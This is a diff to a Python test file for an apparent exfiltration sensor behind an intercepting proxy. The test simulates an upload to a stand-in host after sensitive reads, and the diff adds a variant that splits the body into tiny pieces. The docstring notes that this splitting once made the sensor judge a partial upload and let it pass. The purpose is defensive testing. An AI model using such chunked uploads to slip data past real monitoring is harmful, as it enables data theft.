@@ -526,8 +526,10 @@ def test_actor_that_does_not_trust_the_mitm_ca_gets_nothing(tmp_path):
     assert not ok and env.origin.requests == [] and env.creds.calls == []
 
 
-def test_exfiltration_through_mitm_is_cut_by_the_sensor(tmp_path):
-    """Tainted (web.test) + sensitive read (tools.test), then a similar-size POST through the MITM."""
+@pytest.mark.parametrize("piece", [6600, 5])
+def test_exfiltration_through_mitm_is_cut_by_the_sensor(tmp_path, piece):
+    """Tainted (web.test) + sensitive read (tools.test), then a similar-size POST through the MITM. In tiny pieces it has to wait for its turn; the sensor
+    took that for the end of the upload, judged the part it had, and let it go."""
     async def go():
         lab = Lab({"web.test": ReplyAfter(rec(0x17, 2000), after=1),
                    "tools.test": ReplyAfter(rec(0x17, 5000), after=1)})
@@ -539,8 +541,13 @@ def test_exfiltration_through_mitm_is_cut_by_the_sensor(tmp_path):
             await r.readexactly(n)
             w.close()
         r, w = await env.actor_tls("webhook.test")
+        if piece < 100:
+            env.relay.record_pace = Pace(1, 2000)
         try:
-            resp = await request(r, w, post("webhook.test", 6600), b"z" * 6600)
+            w.write(post("webhook.test", 6600))
+            for at in range(0, 6600, piece):
+                w.write(b"z" * piece)
+            resp = await request(r, w, b"")
         except (asyncio.IncompleteReadError, ConnectionError, TimeoutError, ssl.SSLError):
             resp = b""
         await asyncio.sleep(0.2)
@@ -552,6 +559,7 @@ def test_exfiltration_through_mitm_is_cut_by_the_sensor(tmp_path):
     assert all(q["n"] < 6600 for q in env.origin.requests)  # the body never reached the origin
     cuts = [e for e in env.events() if e["ev"] == "decision" and e.get("decision") == "cut"]
     assert cuts and cuts[0]["dest"] == "webhook.test"
+    assert [e["fwd_out"] < 2500 for e in env.events() if e["ev"] == "close" and e["dest"] == "webhook.test"] == [True]  # the TLS opening
 
 
 def test_precedence_exact_passthrough_beats_wildcard_https():
